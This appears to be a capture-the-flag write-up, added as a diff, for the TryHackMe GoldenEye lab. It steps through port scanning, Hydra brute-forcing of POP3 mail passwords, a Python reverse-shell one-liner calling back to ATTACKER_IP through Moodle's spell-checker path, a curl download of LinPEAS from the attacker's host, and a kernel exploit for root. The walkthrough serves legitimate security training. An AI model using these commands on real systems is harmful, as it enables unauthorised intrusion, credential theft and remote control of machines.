@@ -1,0 +1,135 @@
+##  TryHackMe – GoldenEye 
+
+###  Stage 1: Reconnaissance
+
+#### Phase 1: Discover Open Ports Using Nmap
+export IP_ADDRESS=<target_ip>
+sudo nmap -sV -Pn -n -p- -T aggressive $IP_ADDRESS
+
+ **Result:**
+Found 4 open ports:
+
+* Port 25: SMTP — Postfix smtpd
+* Port 80: HTTP — Apache httpd 2.4.7
+* Port 55006: SSL/POP3 — Dovecot
+* Port 55007: POP3 — Dovecot
+
+#### Phase 2: Deep Scan on Open Ports Only
+sudo nmap -sC -sV -Pn -n -p25,80,55006,55007 -T normal $IP_ADDRESS
+
+
+### Stage 2: Exploring HTTP on Port 80
+
+Visiting `http://<IP>` shows a default page.
+Inside `terminal.js`, a message to the user `boris` is found with a password encoded in HTML.
+
+ **Use CyberChef to decode** the password.
+You now have:
+
+* **Username:** boris
+* **Password:** (decoded from CyberChef)
+
+
+### Stage 3: Interacting with POP3 on Port 55007
+
+Since port 55006 is SSL, port 55007 is used for plain-text interaction. Credentials from earlier don’t work, so we brute-force using Hydra:
+
+####  Brute-force boris’ POP3 Password:
+
+hydra -l boris -P /usr/share/wordlists/fasttrack.txt -f <IP> -s 55007 pop3
+
+Once the password is found, connect using:
+
+```text
+USER boris
+PASS <password>
+LIST
+RETR 1
+RETR 2
+...
+QUIT
+```
+
+ Emails mention usernames like:
+
+root, natalya, xenia, janus, alec
+```
+
+---
+
+### Stage 4: Brute-force POP3 Credentials for More Users
+
+Create a user list and brute-force again:
+hydra -L users.txt -P /usr/share/wordlists/fasttrack.txt -f <IP> -s 55007 pop3
+
+Find `natalya`’s password and log into her mailbox. One email contains **another credential pair**.
+
+
+### 🖥 Stage 5: Access Internal Domain `severnaya-station.com`
+
+Edit `/etc/hosts`:
+sudo vim /etc/hosts
+
+Add:
+<IP> severnaya-station.com
+
+
+Visit `http://severnaya-station.com/gnocertdir` and log in with `xenia`’s credentials.
+Dr. Doak mentions his own account — `doak`.
+
+ Brute-force doak’s password with Hydra and access his mail.
+Find credentials for the internal portal.
+
+Inside “My Private Files,” locate a file named `s3cret.txt`, which points to an image.
+
+###  Stage 6: Extracting Password from Image
+
+Use `exiftool` on the image:
+exiftool image.jpg
+
+In `ImageDescription`, a Base64-encoded string is hidden.
+Decode it → **Admin password retrieved.**
+
+###  Stage 7: Reverse Shell via Moodle 2.2.3 Exploit
+
+Go to:
+Site Administration → Server → System Paths
+
+Paste the **reverse shell payload** into the spell-checker path:
+python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKER_IP",PORT));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'
+
+Then go to:
+Site Administration → Plugins → Text Editors → TinyMCE
+
+* Set the **Spell Engine** to `PSpellShell`.
+* Go to “Add new blog entry” and trigger spell-check.
+
+ Boom! A reverse shell is spawned back to your listener.
+
+###  Stage 8: Privilege Escalation to Root
+
+Transfer **LinPEAS** for enumeration:
+python3 -m http.serve
+
+On the target:
+curl http://<attacker_ip>:8000/linpeas.sh -o linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh
+
+LinPEAS reveals a vulnerable kernel.
+Use **exploit 37292.c** (kernel exploit) to escalate privileges.
+
+🛠 Update the code to use `cc` instead of `gcc`:
+system("cc exploit.c -o root");
+
+Then:
+./root
+ You're now **root**. Flag is hidden in `/root/` or a `.flag` file in home.
+
+##  Key Takeaways
+
+* Use `nmap -p-` for full port scanning.
+* Analyze JS files and image metadata.
+* Brute-force POP3 users with Hydra.
+* Exploit vulnerable plugins manually.
+* Use LinPEAS + kernel exploits for escalation.
